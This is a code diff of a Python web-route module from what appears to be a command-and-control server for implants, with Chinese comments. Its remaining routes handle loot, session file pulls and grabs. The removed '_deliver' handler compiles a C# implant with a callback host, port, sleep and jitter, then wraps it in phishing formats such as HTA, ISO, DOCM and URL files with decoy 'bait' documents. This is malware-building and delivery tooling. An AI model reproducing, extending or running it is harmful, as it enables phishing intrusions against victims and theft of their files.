@@ -1,6 +1,5 @@
 # -*- coding: utf-8 -*-
-"""文件与投递路由：loot / payloads / bait / deliver / share / ls / pull / push /
-grab / collect / upload，以及三个实现辅助 _ls / _upload / _deliver。"""
+"""文件与任务路由：loot / payloads / share / ls / pull / push / grab / collect。"""
 import base64
 import hashlib
 import hmac
@@ -36,20 +35,10 @@ class FileRoutesMixin:
             if not body.get("session"):
                 return h._send(400, {"error": "缺少 session"})
             return self._ls(h, body)
-        if path.startswith("/api/bait/"):
-            return self._route_bait_delete(h, method, path)
         if path.startswith("/api/payloads/"):
             return self._route_payload_item(h, method, path, qs)
         if path == "/api/payloads":
             return self._route_payload_list(h)
-        if path == "/api/deliver/kinds" and method == "GET":
-            return self._route_deliver_kinds(h)
-        if path == "/api/bait" and method == "GET":
-            return self._route_bait_list(h)
-        if path == "/api/upload" and method == "POST":
-            return self._upload(h, h._body())
-        if path == "/api/deliver" and method == "POST":
-            return self._deliver(h, h._body())
         if path == "/api/share" and method == "POST":
             return self._route_share(h)
         if path in ("/api/pull", "/api/push", "/api/grab", "/api/collect") and method == "POST":
@@ -108,20 +97,6 @@ class FileRoutesMixin:
             if not os.path.isfile(fp):
                 return h._send(404, {"error": "文件不存在"})
             return h._stream_path(fp, os.path.basename(fp))
-
-    def _route_bait_delete(self, h, method, path):
-        bdir = os.path.join(os.path.dirname(self.cfg.path), "payloads", "_bait")
-        name = os.path.basename(urllib.parse.unquote(path[len("/api/bait/"):]))
-        fp = os.path.join(bdir, name)
-        if method != "DELETE":
-            return h._send(405, {"error": "只支持 DELETE"})
-        if not name or not os.path.isfile(fp):
-            return h._send(404, {"error": "诱饵不存在: %s" % name})
-        try:
-            os.remove(fp)
-        except OSError as exc:
-            return h._send(500, {"error": "删除失败: %s" % exc})
-        return h._send(200, {"deleted": name})
 
     def _route_payload_item(self, h, method, path, qs):
         pdir = os.path.join(os.path.dirname(self.cfg.path), "payloads")
@@ -203,27 +178,6 @@ class FileRoutesMixin:
         # 就该看到「能直接用的那几个」，而不是测试残留。
         items.sort(key=lambda x: (x["junk"], -x["mtime"]))
         return h._send(200, {"payloads": items, "dir": pdir})
-
-    def _route_deliver_kinds(self, h):
-        from .. import delivery
-        return h._send(200, {
-            "kinds": [{"kind": k, "desc": v}
-                      for k, v in delivery.KINDS.items()],
-            "groups": [{"title": t,
-                        "items": [{"kind": k, "title": n, "hint": d}
-                                  for k, n, d in items]}
-                       for t, items in delivery.GROUPS],
-        })
-
-    def _route_bait_list(self, h):
-        bdir = os.path.join(os.path.dirname(self.cfg.path), "payloads", "_bait")
-        files = []
-        if os.path.isdir(bdir):
-            for n in sorted(os.listdir(bdir)):
-                fp = os.path.join(bdir, n)
-                if os.path.isfile(fp):
-                    files.append({"name": n, "size": os.path.getsize(fp)})
-        return h._send(200, {"files": files, "dir": bdir})
 
     def _route_share(self, h):
         body = h._body()
@@ -332,104 +286,3 @@ class FileRoutesMixin:
             root=body.get("root") or "",
             max_mb=_int(body.get("max_mb"), 50, 1, 2048),
             timeout=_int(body.get("timeout"), 600, 5, 3600))
-
-    def _deliver(self, h, body):
-        """网页端一键生成投递形态（hta/iso/docm/...）。
-
-        与 CLI 的 `deliver` 子命令同源，都是调 delivery.deliver()。
-        区别只在载荷来源：网页端要么复用 payloads 目录里已有的 exe，
-        要么现场编一个 C#（3-8 秒，可接受）；Python 轨要 1-2 分钟，
-        走同步 HTTP 请求会顶到浏览器超时，所以不在这里提供。
-        """
-        srv = self.server
-        kind = (body.get("kind") or "hta").lower()
-
-        from .. import delivery
-        if kind not in delivery.KINDS:
-            return h._send(400, {"error": "不支持的形态: %s" % kind,
-                                 "available": sorted(delivery.KINDS)})
-
-        out_dir = os.path.join(os.path.dirname(self.cfg.path), "payloads")
-        os.makedirs(out_dir, exist_ok=True)
-
-        # 1) 拿载荷 exe
-        exe_path = (body.get("exe") or "").strip()
-        built = None
-        if not exe_path:
-            host = (body.get("host") or "").strip()
-            # 同样补默认域名。这里原本直接 400，投递面板一旦漏传 host
-            # 整条路就断了，而默认域名明明是配置里现成的。
-            if not host:
-                host = (self.cfg.get("default_payload_host") or "").strip()
-            if not host:
-                return h._send(400, {"error": "要么选一个已有载荷，要么填主机地址现场编译"})
-            lang = (body.get("lang") or "cs").lower()
-            if lang != "cs":
-                return h._send(400, {"error": "网页端现场编译只支持 cs（C# 约 3-8 秒）；"
-                                              "Python 轨耗时 1-2 分钟，请用 CLI 的 deliver"})
-            name = (body.get("name") or ("yj_" + os.urandom(3).hex())).strip()
-            spec = {
-                "name": name,
-                "host": host,
-                "port": _int(body.get("port"), 8443, 1, 65535),
-                "transport": body.get("transport") or "tcp",
-                "mode": body.get("mode") or "session",
-                "sleep": _int(body.get("sleep"), 5, 1, 86400),
-                "jitter": _int(body.get("jitter"), 20, 0, 90),
-                "icon": "",
-                "console": False,
-            }
-            if body.get("dns_domain"):
-                spec["dns_domain"] = body["dns_domain"]
-            from ..cs_builder import build_cs
-            try:
-                built = build_cs(srv, spec)
-            except Exception as exc:
-                return h._send(500, {"error": "编译载荷失败: %s" % exc})
-            exe_path = built["path"]
-
-        if exe_path:
-            # 收敛到 payloads 目录：body 里的 exe 是操作员可控字符串，
-            # 早期允许绝对路径直通 → 任意文件读取（把服务器任意文件
-            # 打进投递包再下载回来）。见 _confine 的注释。
-            confined = _confine(out_dir, exe_path)
-            if confined is None:
-                return h._send(400, {"error": "非法的载荷路径: %s" % exe_path})
-            exe_path = confined
-        if not os.path.exists(exe_path):
-            return h._send(400, {"error": "载荷不存在: %s" % exe_path})
-
-        # 2) 包成目标形态
-        kw = {}
-        if kind in ("iso", "img", "zip"):
-            kw["vol"] = body.get("vol") or "DATA"
-            kw["decoy"] = body.get("decoy") or "资料"
-            kw["with_icon"] = True
-            kw["kind_icon"] = body.get("icon_kind") or "folder"
-            # 诱饵真文件：操作员上传到 payloads/_bait 的原件，原样塞进镜像/压缩包
-            bn = (body.get("bait") or "").strip()
-            if bn:
-                # 同 exe：绝对路径直通等于任意文件读取。
-                bp = _confine(os.path.join(out_dir, "_bait"), bn)
-                if bp and os.path.isfile(bp):
-                    kw["bait"] = bp
-        if kind == "url" or kind == "reg":
-            if body.get("unc"):
-                kw["unc"] = body["unc"]
-        if kind == "docm":
-            if body.get("cmd"):
-                kw["cmd"] = body["cmd"]
-        if kind in ("hta", "htm"):
-            kw["title"] = body.get("title") or body.get("display") or "文档"
-
-        try:
-            res = delivery.deliver(exe_path, out_dir, kind=kind,
-                                   name=body.get("display") or None, **kw)
-        except Exception as exc:
-            return h._send(500, {"error": "生成失败: %s" % exc})
-
-        res["artifact_name"] = os.path.basename(res["artifact"])
-        res["payload"] = os.path.basename(exe_path)
-        if built:
-            res["built"] = {"name": built.get("name"), "size": built.get("size")}
-        return h._send(200, _jsonable(res))
